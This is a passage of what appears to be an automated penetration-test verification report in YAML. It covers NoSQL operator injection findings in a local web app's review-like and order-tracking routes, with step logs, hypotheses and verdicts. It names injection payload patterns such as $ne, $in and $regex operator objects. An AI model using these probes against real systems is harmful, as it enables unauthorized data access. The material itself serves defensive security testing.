+    title: NoSQL operator injection in review like — routes/likeProductReviews.ts:25
+    cwe: CWE-943
+    variant: null
+    variant_digest: null
+  class: injection
+  eligibility:
+    status: dynamic
+    reason: 'proof: behavioural-difference'
+  verdict: inconclusive
+  confidence: low
+  rationale: 'The error-probe control-character checks on the id input did not raise
+    an engine error, and the subsequent boolean operator_challenge=nosql control set
+    could not be evaluated cleanly: the baseline request (step 14) itself performed
+    the ''like'' action, consuming the like for that review, so the following true-control
+    request with the same underlying id via $in (step 15) returned 403 ''Not allowed''
+    only because the review was already liked by this user from the baseline call,
+    not as a disproof of injection. This state-consumption confound means the recorded
+    control set does not establish a stable true/false split distinguishing injected
+    operator behavior from ordinary behavior. No further identical write attempts
+    remain within budget to re-run with a fresh, unliked review id. Source review
+    (step 1) confirms req.body.id flows unvalidated into _id predicates for findOne/update,
+    which is consistent with the finding''s described mechanism, but behavioral-difference
+    proof requires a clean confirmed control set which was not obtained here.'
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations:
+  - Source at routes/likeProductReviews.ts:25 shows req.body.id used directly as _id
+    in findOne/update without validation, consistent with the reported mechanism.
+  - Control-character error probe (steps 5-8) found no engine-error difference between
+    break and balance $regex payloads.
+  - Boolean operator_challenge control set (steps 14-15) was confounded by the baseline
+    request itself changing state (liking the review), making the true-control's 403
+    inconclusive rather than a disproof.
+  - 'Prerequisite read: GET /rest/products/1/reviews, a request this finding''s test
+    needed but the assessment does not name (VER-047).'
+  - 'Experiment without proof: no syntax-breaking metacharacter raised a backend engine
+    error; a generic failure or a validation message is not proof'
+  - 'Experiment without proof: the controls stopped at step 15, where control ''true
+    #1'' was refused (HTTP 403)'
+  limits_hit: null
+  evidence:
+  - kind: har
+    path: evidence/T-097-poc.har
+    redacted: true
+    sha256: 94784ceea5a4686b95294da4d2e28e68ea03026da664d78c040c01ea27d0417b
+    note: may show target data; review before sharing
+  - kind: screenshot
+    path: evidence/T-097-nosql-operator-injection-in-review-like-http-1.png
+    sha256: 51f84e9fbbbdc156dc5bed8a9b7586d4f701946789ee8ba5d426d9c833efbb9e
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 6
+    composed_by: verifier
+  poc:
+    file: evidence/T-097-poc.har
+    steps:
+    - step: 3
+      line: http_request GET http://127.0.0.1:32768/rest/products/1/reviews as account-1
+        → 200, 369 bytes
+      decisive: false
+    - step: 5
+      line: http_request POST http://127.0.0.1:32768/rest/products/reviews as account-1
+        → 400, 24 bytes
+      decisive: false
+    - step: 6
+      line: http_request POST http://127.0.0.1:32768/rest/products/reviews as account-1
+        → 404, 21 bytes
+      decisive: false
+    - step: 7
+      line: http_request POST http://127.0.0.1:32768/rest/products/reviews as account-1
+        → 400, 24 bytes
+      decisive: false
+    - step: 8
+      line: http_request POST http://127.0.0.1:32768/rest/products/reviews as account-1
+        → 404, 21 bytes
+      decisive: false
+    - step: 14
+      line: http_request POST http://127.0.0.1:32768/rest/products/reviews as account-1
+        → 200, 316 bytes
+      decisive: false
+    - step: 15
+      line: http_request POST http://127.0.0.1:32768/rest/products/reviews as account-1
+        → 403, 23 bytes
+      decisive: false
+    shown: []
+  planning:
+  - step: 4
+    path: /rest/products/reviews
+    hypothesis: The Verifier's control-character probe on this input, run before the
+      declared experiment (VER-054)
+  - step: 12
+    path: /rest/products/reviews
+    hypothesis: 'The id field in POST /rest/products/reviews is used unvalidated as
+      the _id predicate for findOne/update: a NoSQL operator object like {"$ne":<nonexistent-marked-id>}
+      matches some real review (success), while {"$eq":<nonexistent-marked-id>} matches
+      none (404), proving operator injection via behavioral difference.'
+  - step: 13
+    path: /rest/products/reviews
+    hypothesis: The id field in POST /rest/products/reviews is used unvalidated as
+      the _id MongoDB predicate; a NoSQL operator object injected via bracket-style
+      challenge (q[$in] style membership controls) changes which review matches, proving
+      operator injection via behavioral difference (status/404 vs match).
+  evidence_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Review not started: no confirmed variant to present.'
+    issues: []
+    presentations: []
+    variants:
+    - T-097
+  technical_review:
+    status: clear
+    rounds: 0
+    reviews: 1
+    inspected_steps: []
+    reason: No unresolved technical objections in the reviewed attempts.
+    issues: []
+    observations:
+    - step: 14
+      status: observed
+      review: 1
+      summary: Baseline request with literal id successfully liked the review (likesCount
+        0->1, likedBy updated), which itself consumed the per-user like state for
+        that review.
+    - step: 15
+      status: open
+      review: 1
+      summary: Follow-up request with {$in:[literal id]} returned 403 'Not allowed',
+        but this is confounded by step 14 already having liked the same review for
+        this user, so it cannot distinguish injection-driven matching from ordinary
+        re-like rejection.
+  selection_reason: null
+  target_location:
+    source_file: routes/likeProductReviews.ts
+    source_line: null
+  request_sources:
+  - assessment
+  timing:
+    started: '2026-12-22T19:16:45.507703Z'
+    finished: '2026-12-22T19:18:20.013160Z'
+  readiness: ready
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+- result_id: VF-004
+  finding_ref:
+    id: T-043
+    match_key: routes/trackorder.ts|CWE-943
+    instance: routes/trackOrder.ts:18
+    title: NoSQL $where injection in order tracking
+    cwe: CWE-943
+    variant: variant-002
+    variant_digest: 2af38ad291a236f0e48d566c31313600cc9c702e1306591a4c14977db841b7b6
+  class: injection
+  eligibility:
+    status: dynamic
+    reason: 'proof: behavioural-difference'
+  verdict: not-attempted
+  confidence: null
+  rationale: 'not tested: the finding was already confirmed through variant-001'
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: routes/trackOrder.ts
+    source_line: null
+  readiness: conditional
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+- result_id: VF-005
+  finding_ref:
+    id: T-043
+    match_key: routes/trackorder.ts|CWE-943
+    instance: routes/trackOrder.ts:18
+    title: NoSQL $where injection in order tracking
+    cwe: CWE-943
+    variant: variant-003
+    variant_digest: 2bcd5dcb3d9e89100a3b11c9076b1febcbc3f02d2d49460a304c1429696f1f16
+  class: injection
+  eligibility:
+    status: dynamic
+    reason: 'proof: behavioural-difference'
+  verdict: not-attempted
+  confidence: null
+  rationale: 'not tested: the finding was already confirmed through variant-001'
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: routes/trackOrder.ts
+    source_line: null
+  readiness: conditional
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
